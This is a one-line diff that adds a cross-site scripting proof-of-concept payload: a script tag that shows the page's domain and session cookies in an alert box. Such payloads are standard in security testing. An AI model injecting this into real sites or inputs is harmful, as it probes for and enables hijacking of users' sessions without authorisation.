@@ -1,0 +1,1 @@
+<script>alert("Domain: " + document.domain + "\n" + "Session-cookies: " + document.cookie)</script>
